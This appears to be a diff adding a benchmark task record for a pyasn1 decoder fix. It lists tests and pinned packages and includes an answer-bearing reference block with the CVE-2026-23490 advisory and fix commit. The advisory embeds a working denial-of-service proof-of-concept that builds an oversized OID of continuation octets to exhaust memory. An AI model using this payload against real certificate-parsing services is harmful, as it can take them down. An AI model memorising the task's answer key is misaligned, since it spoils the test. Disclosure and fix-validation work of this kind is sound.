+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedIndefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedIndefModeSubst",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedIndefModeSubstV04",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithDefaultedDefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithDefaultedDefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithDefaultedIndefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithDefaultedIndefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalAndDefaultedDefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalAndDefaultedDefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalAndDefaultedDefModeReordered",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalAndDefaultedIndefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalAndDefaultedIndefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalAndDefaultedIndefModeReordered",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalDefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalDefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalIndefMode",
+    "tests.codec.ber.test_decoder.SetDecoderWithSchemaTestCase::testWithOptionalIndefModeChunked",
+    "tests.codec.ber.test_decoder.SetOfDecoderTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.SetOfDecoderTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.SetOfDecoderTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.SetOfDecoderTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.SetOfDecoderTestCase::testSchemalessDecoder",
+    "tests.codec.ber.test_decoder.SetOfDecoderWithSchemaTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.SetOfDecoderWithSchemaTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.SetOfDecoderWithSchemaTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.SetOfDecoderWithSchemaTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.UTF8StringDecoderTestCase::testDecoder",
+    "tests.codec.ber.test_decoder.UnicodeTestCase::testFail",
+    "tests.codec.ber.test_decoder.UniversalStringDecoderTestCase::testDecoder"
+  ],
+  "test_files": [
+    "tests/codec/ber/test_decoder.py"
+  ],
+  "python": "3.8",
+  "n_before_pass": 238,
+  "n_after_pass": 246,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.15",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.2",
+    "pip==23.0.1",
+    "pluggy==1.5.0",
+    "pytest==8.3.5",
+    "pytest-asyncio==0.24.0",
+    "pytest-mock==3.14.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.4",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==57.5.0",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing_extensions==4.13.2",
+    "tzdata==2026.6",
+    "urllib3==2.2.3",
+    "wheel==0.44.0"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-63vm-454h-vhhq",
+      "summary": "pyasn1 has a DoS vulnerability in decoder",
+      "details": "### Summary\n\nAfter reviewing pyasn1 v0.6.1 a Denial-of-Service issue has been found that leads to memory exhaustion from malformed RELATIVE-OID with excessive continuation octets.\n\n### Details\n\nThe integer issue can be found in the decoder as `reloid += ((subId << 7) + nextSubId,)`: https://github.com/pyasn1/pyasn1/blob/main/pyasn1/codec/ber/decoder.py#L496\n\n### PoC\n\nFor the DoS:\n```py\nimport pyasn1.codec.ber.decoder as decoder\nimport pyasn1.type.univ as univ\nimport sys\nimport resource\n\n# Deliberately set memory limit to display PoC\ntry:\n    resource.setrlimit(resource.RLIMIT_AS, (100*1024*1024, 100*1024*1024))\n    print(\"[*] Memory limit set to 100MB\")\nexcept:\n    print(\"[-] Could not set memory limit\")\n\n# Test with different payload sizes to find the DoS threshold\npayload_size_mb = int(sys.argv[1])\n\nprint(f\"[*] Testing with {payload_size_mb}MB payload...\")\n\npayload_size = payload_size_mb * 1024 * 1024\n# Create payload with continuation octets\n# Each 0x81 byte indicates continuation, causing bit shifting in decoder\npayload = b'\\x81' * payload_size + b'\\x00'\nlength = len(payload)\n\n# DER length encoding (supports up to 4GB)\nif length < 128:\n    length_bytes = bytes([length])\nelif length < 256:\n    length_bytes = b'\\x81' + length.to_bytes(1, 'big')\nelif length < 256**2:\n    length_bytes = b'\\x82' + length.to_bytes(2, 'big')\nelif length < 256**3:\n    length_bytes = b'\\x83' + length.to_bytes(3, 'big')\nelse:\n    # 4 bytes can handle up to 4GB\n    length_bytes = b'\\x84' + length.to_bytes(4, 'big')\n\n# Use OID (0x06) for more aggressive parsing\nmalicious_packet = b'\\x06' + length_bytes + payload\n\nprint(f\"[*] Packet size: {len(malicious_packet) / 1024 / 1024:.1f} MB\")\n\ntry:\n    print(\"[*] Decoding (this may take time or exhaust memory)...\")\n    result = decoder.decode(malicious_packet, asn1Spec=univ.ObjectIdentifier())\n\n    print(f'[+] Decoded successfully')\n    print(f'[!] Object size: {sys.getsizeof(result[0])} bytes')\n\n    # Try to convert to string\n    print('[*] Converting to string...')\n    try:\n        str_result = str(result[0])\n        print(f'[+] String succeeded: {len(str_result)} chars')\n        if len(str_result) > 10000:\n            print(f'[!] MEMORY EXPLOSION: {len(str_result)} character string!')\n    except MemoryError:\n        print(f'[-] MemoryError during string conversion!')\n    except Exception as e:\n        print(f'[-] {type(e).__name__} during string conversion')\n\nexcept MemoryError:\n    print('[-] MemoryError: Out of memory!')\nexcept Exception as e:\n    print(f'[-] Error: {type(e).__name__}: {e}')\n\n\nprint(\"\\n[*] Test completed\")\n```\n\n\nScreenshots with the results:\n\n#### DoS\n<img width=\"944\" height=\"207\" alt=\"Screenshot_20251219_160840\" src=\"https://github.com/user-attachments/assets/68b9566b-5ee1-47b0-a269-605b037dfc4f\" />\n\n<img width=\"931\" height=\"231\" alt=\"Screenshot_20251219_152815\" src=\"https://github.com/user-attachments/assets/62eacf4f-eb31-4fba-b7a8-e8151484a9fa\" />\n\n#### Leak analysis\n\nA potential heap leak was investigated but came back clean:\n```\n[*] Creating 1000KB payload...\n[*] Decoding with pyasn1...\n[*] Materializing to string...\n[+] Decoded 2157784 characters\n[+] Binary representation: 896001 bytes\n[+] Dumped to heap_dump.bin\n\n[*] First 64 bytes (hex):\n  01020408102040810204081020408102040810204081020408102040810204081020408102040810204081020408102040810204081020408102040810204081\n\n[*] First 64 bytes (ASCII/hex dump):\n  0000: 01 02 04 08 10 20 40 81 02 04 08 10 20 40 81 02  ..... @..... @..\n  0010: 04 08 10 20 40 81 02 04 08 10 20 40 81 02 04 08  ... @..... @....\n  0020: 10 20 40 81 02 04 08 10 20 40 81 02 04 08 10 20  . @..... @..... \n  0030: 40 81 02 04 08 10 20 40 81 02 04 08 10 20 40 81  @..... @..... @.\n\n[*] Digit distribution analysis:\n  '0':  10.1%\n  '1':   9.9%\n  '2':  10.0%\n  '3':   9.9%\n  '4':   9.9%\n  '5':  10.0%\n  '6':  10.0%\n  '7':  10.0%\n  '8':   9.9%\n  '9':  10.1%\n```\n\n### Scenario\n\n1. An attacker creates a malicious X.509 certificate.\n2. The application validates certificates.\n3. The application accepts the malicious certificate and tries decoding resulting in the issues mentioned above.\n\n### Impact\n\nThis issue can affect resource consumption and hang systems or stop services.\nThis may affect:\n- LDAP servers\n- TLS/SSL endpoints\n- OCSP responders\n- etc.\n\n### Recommendation\n\nAdd a limit to the allowed bytes in the decoder.",
+      "aliases": [
+        "CVE-2026-23490",
+        "PYSEC-2026-1810"
+      ],
+      "published": "2026-01-16T19:19:25Z",
+      "modified": "2026-09-10T03:49:54.331513613Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-400",
+        "CWE-770"
+      ],
+      "affected": [
+        {
+          "package": "pyasn1",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0.6.1"
+                },
+                {
+                  "fixed": "0.6.2"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/pyasn1/pyasn1/security/advisories/GHSA-63vm-454h-vhhq"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-23490"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pyasn1/pyasn1/commit/be353d755f42ea36539b4f5053c652ddf56979a6"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pyasn1/pyasn1/commit/3908f144229eed4df24bd569d16e5991ace44970"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4148"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4147"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4146"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4145"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4144"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4143"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4142"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4141"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4140"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4139"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4138"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:39894"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:3959"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:3958"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2302"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:41928"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:42644"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:4943"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:54757"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:5606"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/security/cve/CVE-2026-23490"
+        },
+        {
+          "type": "WEB",
+          "url": "https://bugzilla.redhat.com/show_bug.cgi?id=2430472"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-63vm-454h-vhhq"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/pyasn1/pyasn1"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pyasn1/pyasn1/blob/0f07d7242a78ab4d129b26256d7474f7168cf536/pyasn1/codec/ber/decoder.py#L496"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pyasn1/pyasn1/releases/tag/v0.6.2"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/advisory-database/tree/main/vulns/pyasn1/PYSEC-2026-1810.yaml"
+        },
+        {
+          "type": "WEB",
+          "url": "https://lists.debian.org/debian-lts-announce/2026/02/msg00002.html"
+        },
+        {
+          "type": "WEB",
+          "url": "https://pypi.org/project/pyasn1"
+        },
+        {
+          "type": "WEB",
+          "url": "https://security.access.redhat.com/data/csaf/v2/vex/2026/cve-2026-23490.json"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2300"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2299"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2221"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:19712"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:1906"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:1905"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:1904"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:1903"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:17611"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:17595"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:17446"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:14020"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:13553"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:13545"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:13512"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:13508"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:37275"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:3359"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:3354"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:30088"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:28042"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2758"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2712"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:24977"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:24866"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2486"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2483"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2460"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2453"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:24483"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:24476"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2309"
+        },
+        {
+          "type": "WEB",
+          "url": "https://access.redhat.com/errata/RHSA-2026:2303"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-63vm-454h-vhhq",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "be353d755f42ea36539b4f5053c652ddf56979a6",
+      "authored_at": "2026-01-16T08:57:23-08:00",
+      "committed_at": "2026-01-16T08:57:23-08:00",
+      "message": "Merge commit from fork\n\nAdd limit of 20 continuation octets per OID arc to prevent a potential memory\nexhaustion from excessive continuation bytes input.",
+      "url": "https://github.com/pyasn1/pyasn1/commit/be353d755f42ea36539b4f5053c652ddf56979a6"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T13:58:06+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
